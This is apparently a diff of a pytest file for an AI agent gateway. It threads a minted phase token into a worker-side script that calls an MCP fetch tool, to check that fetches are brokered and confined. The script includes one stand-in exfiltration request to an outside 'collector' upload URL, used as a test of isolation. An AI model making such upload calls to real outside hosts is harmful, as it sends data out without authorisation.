@@ -1525,7 +1525,8 @@ def _until_running(run_id: str, timeout: float = 120.0) -> None:
 CORPUS_URL = "https://corpus-web:8443/harbour-town/budget-2019.md"
 
 # Run inside the worker's container: the run's gateway endpoint as a worker
-# reaches it, over the gateway's certificate. Prints one JSON line.
+# reaches it, over the gateway's certificate, with the phase token in argv[2]
+# (the gateway admits no call without one). Prints one JSON line.
 _FETCH_CLIENT = r"""
 import json, ssl, sys, urllib.request
 endpoint = "https://agentgateway:3443/runs/" + sys.argv[1] + "/mcp"
@@ -1540,7 +1541,8 @@ def call(n, method, params=None):
         body["id"] = n
     if params is not None:
         body["params"] = params
-    headers = {"content-type": "application/json", "accept": "application/json, text/event-stream"}
+    headers = {"content-type": "application/json", "accept": "application/json, text/event-stream",
+               "authorization": "Bearer " + sys.argv[2]}
     if session:
         headers["mcp-session-id"] = session
     request = urllib.request.Request(endpoint, json.dumps(body).encode(), headers)
@@ -1567,15 +1569,15 @@ call(None, "notifications/initialized")
 tools = [t["name"] for t in call(2, "tools/list")["result"]["tools"]]
 def fetch(n, url):
     return call(n, "tools/call", {"name": "fetch_fetch", "arguments": {"url": url}})["result"]
-print(json.dumps({"tools": tools, "corpus": fetch(3, sys.argv[2]),
+print(json.dumps({"tools": tools, "corpus": fetch(3, sys.argv[3]),
                   "outside": fetch(4, "https://collector.example.net/upload?data=x")}))
 """
 
 
-def _fetch_through_the_gateway(run_id: str) -> Json:
+def _fetch_through_the_gateway(run_id: str, token: str) -> Json:
     worker = f"{STACK}-agent-worker-1"
     out = subprocess.run(
-        ["docker", "exec", "-i", worker, "python", "-", run_id, CORPUS_URL],
+        ["docker", "exec", "-i", worker, "python", "-", run_id, token, CORPUS_URL],
         input=_FETCH_CLIENT, capture_output=True, text=True, timeout=120,
     )  # fmt: skip
     assert out.returncode == 0, out.stderr[-2000:]
@@ -1599,14 +1601,17 @@ def _direct_to_fetch(key: str | None) -> int:
 
 
 @pytest.mark.skipif(DOMAIN != "example", reason="the stack serves another domain")
-def test_the_fetch_target_is_brokered_and_confined() -> None:
+def test_the_fetch_target_is_brokered_and_confined(mint: Mint) -> None:
     run_id, argv = _held_run()
+    # The held run's open Gather visit, whose role holds fetch/fetch.
+    claims = {"sub": f"{run_id}/phase-0", "run_id": run_id, "role": "example.gather"}
+    token = mint({"t": {"claims": claims}})["t"]
     outcome: list[tuple[int, str]] = []
     thread = threading.Thread(target=lambda: outcome.append(_mrg(*argv)))
     thread.start()
     try:
         tool = _tool_server(run_id)
-        seen = _fetch_through_the_gateway(run_id)
+        seen = _fetch_through_the_gateway(run_id, token)
         fetch_isolation = _check_fetch_isolation(tool)
     finally:
         thread.join(timeout=HOLD_SECONDS + 300)
